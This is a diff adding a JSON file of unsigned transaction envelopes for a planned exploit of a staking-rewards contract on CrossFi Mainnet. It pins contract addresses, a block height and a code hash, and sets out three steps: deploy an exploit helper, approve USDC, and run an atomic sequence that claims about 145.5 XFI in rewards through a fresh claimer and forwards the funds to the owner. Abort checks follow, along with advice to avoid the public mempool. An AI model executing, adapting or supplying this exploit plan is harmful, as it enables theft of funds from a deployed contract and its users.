@@ -1,0 +1,67 @@
+{
+  "chain_id": 4158,
+  "chain": "CrossFi Mainnet",
+  "chain_cosmos_id": "crossfi-mainnet-1",
+  "status": "NO-GO / chain halted at height 10748935 since 2026-09-15T22:00:11.471677161Z",
+  "note": "Reference unsigned transaction envelopes for the atomic path. The preferred executable path is broadcast/script/XAppExploit.s.sol via run.sh --broadcast (guarded). This file contains no key and no signed transaction. Replace <OWNER>, <XAPP_EXPLOIT>, <NONCE> locally at broadcast time. Do not broadcast on a public pool; no private relay exists on CrossFi.",
+  "pinned_state": {
+    "height": 10748935,
+    "staking_lpusd": "0xBA9826C84304118bd444EFC6980753aA8083b4A4",
+    "pair_lpusd": "0xae5BcC1Ef83CC3d3a8f69E9eB5380458eDbC1788",
+    "usdc": "0x7bBcE15166bBc008EC1aDF9b3D6bbA0602FCE7Ba",
+    "xusd": "0x8BD5Fe9286B039cc38d9B63865A8E87736382CCF",
+    "max_T_lp_units": "2357113441022",
+    "expected_xfi_payout_wei": "145502950933771649672",
+    "expected_residual_wei": "13431966"
+  },
+  "steps": [
+    {
+      "step": 1,
+      "description": "Deploy XAppExploit(owner) helper (includes FreshClaimer child). Constructor args: owner=<OWNER>.",
+      "chainId": 4158,
+      "from": "<OWNER>",
+      "to": null,
+      "value": "0x0",
+      "gas": "0x1d4c0",
+      "maxFeePerGas": "0x746a528800",
+      "maxPriorityFeePerGas": "0x746a528800",
+      "nonce": "<NONCE>",
+      "data": "<creation bytecode + abi.encode(address owner); use forge script script/XAppExploit.s.sol>"
+    },
+    {
+      "step": 2,
+      "description": "Approve helper to pull max USDC (optional if allowance already set). USDC.approve(XAPP_EXPLOIT, uint256.max).",
+      "chainId": 4158,
+      "from": "<OWNER>",
+      "to": "0x7bBcE15166bBc008EC1aDF9b3D6bbA0602FCE7Ba",
+      "value": "0x0",
+      "gas": "0x11170",
+      "maxFeePerGas": "0x746a528800",
+      "maxPriorityFeePerGas": "0x746a528800",
+      "nonce": "<NONCE+1>",
+      "data": "0x095ea7b3"
+    },
+    {
+      "step": 3,
+      "description": "Run atomic exploit XAppExploit.run(maxUsdcRaw=8000000): pulls <=8 USDC, mints T lpUSD LP, stakes, transfers receipt to fresh claimer, getReward() pays 145.502950933771649672 XFI, withdraws LP, burns LP, swaps XUSD->USDC, forwards USDC/XFI to owner. If receipt reward already drained or chain halted, whole tx reverts (gas loss only).",
+      "chainId": 4158,
+      "from": "<OWNER>",
+      "to": "<XAPP_EXPLOIT>",
+      "value": "0x0",
+      "gas": "0x2dc6c0",
+      "maxFeePerGas": "0x746a528800",
+      "maxPriorityFeePerGas": "0x746a528800",
+      "nonce": "<NONCE+2>",
+      "data": "run(uint256 maxUsdcRaw) selector + abi.encode(8000000)"
+    }
+  ],
+  "abort_if": [
+    "eth_chainId != 4158",
+    "latest block height <= 10748935 or block timestamp older than 120s (CrossFi currently halted)",
+    "target code hash != 0xec77897a141bc0972765705e9b5c0141a1f89cfc052c2f977dd321cfbed50a10",
+    "StakingRewardsNative.paused() == true",
+    "periodFinish() >= block.timestamp or rewardPerToken() != rewardPerTokenStored()",
+    "contract native balance < T*RPT/1e18 or fresh claimer already used",
+    "USDC balance/allowance below ~6.86 USDC (6,851,132 raw) plus fee buffer"
+  ]
+}
